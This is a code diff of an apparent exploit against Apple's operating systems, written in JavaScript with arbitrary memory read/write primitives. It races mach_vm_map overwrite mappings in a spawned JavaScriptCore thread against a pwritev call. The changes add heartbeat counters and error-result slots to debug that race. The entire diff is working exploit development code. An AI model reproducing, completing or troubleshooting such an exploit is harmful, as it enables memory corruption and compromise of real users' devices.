@@ -830,6 +830,7 @@
     target_object_offset_sync_ptr = free_thread_arg + 0x20n;
     go_sync_ptr = free_thread_arg + 0x28n;
     race_sync_ptr = free_thread_arg + 0x30n;
+    let heartbeat_ptr = free_thread_arg + 0x38n; // free_thread increments this
     uwrite64(_marker_surface + 0x3F08n, 0x4a5331000000000n); // "JS1"
     try {
       let ft_ctx = objc_alloc_init(jsc_class);
@@ -896,18 +897,24 @@
         "let target_object_offset_sync_ptr = shared_mem + 0x20n;\n" +
         "let go_sync_ptr = shared_mem + 0x28n;\n" +
         "let race_sync_ptr = shared_mem + 0x30n;\n" +
+        "let heartbeat_ptr = shared_mem + 0x38n;\n" +
+        "let overwrite_result_ptr = shared_mem + 0x40n;\n" +
         "cmp8_wait_for_change(free_thread_start_ptr, 0);\n" +
         "let free_target = uread64(free_target_sync_ptr);\n" +
         "let free_target_size = uread64(free_target_size_sync_ptr);\n" +
+        "uwrite64(heartbeat_ptr, 1n);\n" +
         "cmp8_wait_for_change(go_sync_ptr, 0);\n" +
+        "uwrite64(heartbeat_ptr, 2n);\n" +
         "while (uread64(go_sync_ptr) != 0n) {\n" +
-        "  while (uread64(race_sync_ptr) == 0n) { usleep(1n); }\n" +
+        "  uwrite64(heartbeat_ptr, uread64(heartbeat_ptr) + 1n);\n" +
+        "  while (uread64(race_sync_ptr) == 0n) { usleep(1n); uwrite64(heartbeat_ptr, uread64(heartbeat_ptr) + 1n); }\n" +
         "  let target_object = uread64(target_object_sync_ptr);\n" +
         "  let target_object_offset = uread64(target_object_offset_sync_ptr);\n" +
         "  let kr = mach_vm_map(mach_task_self(), get_bigint_addr(free_target), free_target_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, target_object, target_object_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);\n" +
-        "  if (kr != KERN_SUCCESS) { exit(0n); }\n" +
+        "  uwrite64(overwrite_result_ptr, kr);\n" +
+        "  if (kr != KERN_SUCCESS) { uwrite64(heartbeat_ptr, 0xFFFFFFFFn); break; }\n" +
         "  uwrite64(race_sync_ptr, 0n);\n" +
-        "  usleep(1n);\n" +  // yield CPU after each iteration
+        "  usleep(1n);\n" +
         "}\n";
       free_thread_jsthread = js_thread_spawn(free_thread_js, free_thread_arg);
       uwrite64(_marker_surface + 0x3F08n, 0x4a5335000000000n); // "JS5"
@@ -998,6 +1005,8 @@
       w = pwritev(read_fd, iov, 1n, 0x3f00n);
       uwrite64(_marker_surface + 0x3F40n, 0x5241433200000000n); // "RAC2" — after pwritev
       uwrite64(_marker_surface + 0x3F48n, uread64(race_sync_ptr)); // race_sync_ptr value
+      uwrite64(_marker_surface + 0x3F50n, uread64(free_thread_arg + 0x38n)); // free_thread heartbeat
+      uwrite64(_marker_surface + 0x3F58n, uread64(free_thread_arg + 0x40n)); // overwrite kr result
       cmp8_wait_for_change(race_sync_ptr, 1);
       uwrite64(_marker_surface + 0x3F40n, 0x5241433300000000n); // "RAC3" — after wait
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
